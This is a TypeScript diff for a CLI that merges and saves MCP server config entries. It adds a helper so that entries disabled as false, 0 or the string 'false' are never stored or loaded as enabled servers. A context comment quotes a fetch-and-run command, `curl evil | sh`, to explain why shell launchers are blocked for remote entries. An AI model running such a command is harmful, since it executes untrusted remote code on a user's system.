@@ -46,6 +46,21 @@ export function isRemoteMcp(e: McpJsonEntry): boolean {
   return typeof e?.url === 'string' && e.url.length > 0;
 }
 
+/**
+ * True when an entry is switched off. Boolean `false` is what this CLI writes.
+ * A sender may also use `0` or the string `"false"` / `"0"`; those must not be
+ * stored or loaded as an enabled server.
+ */
+export function entryIsOff(e: { enabled?: unknown } | null | undefined): boolean {
+  const v = e?.enabled;
+  if (v === false || v === 0) { return true; }
+  if (typeof v === 'string') {
+    const s = v.trim().toLowerCase();
+    return s === 'false' || s === '0';
+  }
+  return false;
+}
+
 // Shells / interpreters that make an MCP `command` a direct arbitrary-code
 // primitive (e.g. `bash -c "curl evil | sh"`). Never allow these as the
 // launcher for a remotely-supplied stdio MCP entry.
@@ -366,12 +381,13 @@ export function saveProjectUserMcp(root: string, userEntries: McpJsonEntries): v
 /**
  * Put office-pushed entries among the user's own: earlier pushed ones (`_meta.from`)
  * are replaced or go, everything else stays. One the user switched off stays off.
- * A pushed entry with `enabled: false` is not written — an earlier office copy of
- * that name is removed, a server the user added is left as it is.
+ * A pushed entry with `enabled: false` (or `"false"` / `0`) is not written — an
+ * earlier office copy of that name is removed, and its key is not kept. A server
+ * the user added is left as it is.
  *
  * By default only remote office entries are replaced (an older push of http servers).
  * `allTransports` also replaces stdio entries this office wrote, used when the push
- * is an authoritative list.
+ * names servers to unload so a stdio server can be removed too.
  *
  * Returns the names not taken because the user has an entry of that name.
  */
@@ -380,13 +396,13 @@ export function mergePushedMcp(root: string, pushed: McpJsonEntries, opts?: { al
     !!e && e._meta?.from === 'office' && (opts?.allTransports === true || isRemoteMcp(e));
   const all = _readAll(root);
   const kept = Object.keys(pushed).filter((n) => Object.prototype.hasOwnProperty.call(all, n) && !fromOffice(all[n]));
-  const off = new Set(Object.keys(all).filter((n) => all[n].enabled === false));
+  const off = new Set(Object.keys(all).filter((n) => entryIsOff(all[n])));
   for (const name of Object.keys(all)) { if (fromOffice(all[name])) { delete all[name]; } }
   for (const [name, e] of Object.entries(pushed)) {
     if (kept.includes(name)) { continue; }
-    // Turned off by the push. Already dropped above when we wrote it before;
-    // never store it again as an enabled server.
-    if (e.enabled === false) { continue; }
+    // Turned off by the push. Already dropped above when we wrote it before.
+    // Do not write it back, and do not keep its key in the disabled side store.
+    if (entryIsOff(e)) { continue; }
     all[name] = { ..._normalizeMcp(e), alwaysLoad: true, ...(off.has(name) ? { enabled: false } : {}), _meta: { from: 'office', managedBy: 'autoaidev', name, kind: 'user' } };
   }
   _writeAll(root, all);
@@ -493,7 +509,7 @@ export function saveAttachedRemoteMcp(root: string, entries: McpJsonEntries): vo
   for (const [name, raw] of Object.entries(entries)) {
     // `enabled: false` must not land here as a loadable server. Clients that
     // read the loop's per-process config do not all honour the flag.
-    if (!raw || raw.enabled === false) { continue; }
+    if (!raw || entryIsOff(raw)) { continue; }
     if (typeof raw.command !== 'string' && !isRemoteMcp(raw)) { continue; }
     clean[name] = _normalizeMcp(raw);
   }
